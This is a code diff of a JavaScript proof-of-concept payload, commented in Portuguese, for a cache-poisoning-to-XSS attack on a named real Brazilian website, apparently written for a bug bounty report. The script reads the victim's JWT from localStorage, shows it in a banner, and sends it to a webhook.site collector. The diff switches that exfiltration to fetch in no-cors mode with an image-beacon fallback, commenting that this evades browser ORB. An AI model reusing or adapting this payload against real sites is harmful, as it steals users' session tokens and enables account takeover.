@@ -1,8 +1,6 @@
 /* PoC - cache poisoning XFH -> XSS (brasilescola.uol.com.br)
-   Executado como modulo cross-origin a partir do host envenenado.
    1) banner visivel com o JWT lido do localStorage
-   2) alert() com o token (prova interativa)
-   3) envia o token ao coletor (webhook.site) */
+   2) envia o token ao webhook.site via fetch(no-cors) */
 (function () {
   var token = '';
   try {
@@ -18,15 +16,15 @@
   box.textContent = 'XSS executado em ' + location.origin + ' | token (' + token.length + ' chars): ' + token.slice(0, 40) + '...';
   (document.body || document.documentElement).appendChild(box);
 
-  // 2) alert com o token (visivel para o triager)
-  setTimeout(function () {
-    alert('XSS em ' + location.origin + '\n\nJWT (' + token.length + ' chars):\n' + token);
-  }, 300);
-
-  // 3) exfiltracao para o webhook.site
-  var img = new Image();
-  img.src = 'https://webhook.site/e20543b7-33af-44e4-8180-683ae1e85cd2?token=' +
-    encodeURIComponent(token) +
-    '&origin=' + encodeURIComponent(location.origin) +
-    '&r=' + Math.random();
+  // 2) exfiltracao (fetch no-cors nao sofre ORB)
+  try {
+    fetch('https://webhook.site/e20543b7-33af-44e4-8180-683ae1e85cd2?token=' +
+          encodeURIComponent(token) +
+          '&origin=' + encodeURIComponent(location.origin) +
+          '&r=' + Math.random(),
+          { mode: 'no-cors', keepalive: true });
+  } catch (e) {
+    var img = new Image();
+    img.src = 'https://webhook.site/e20543b7-33af-44e4-8180-683ae1e85cd2?token=' + encodeURIComponent(token);
+  }
 })();
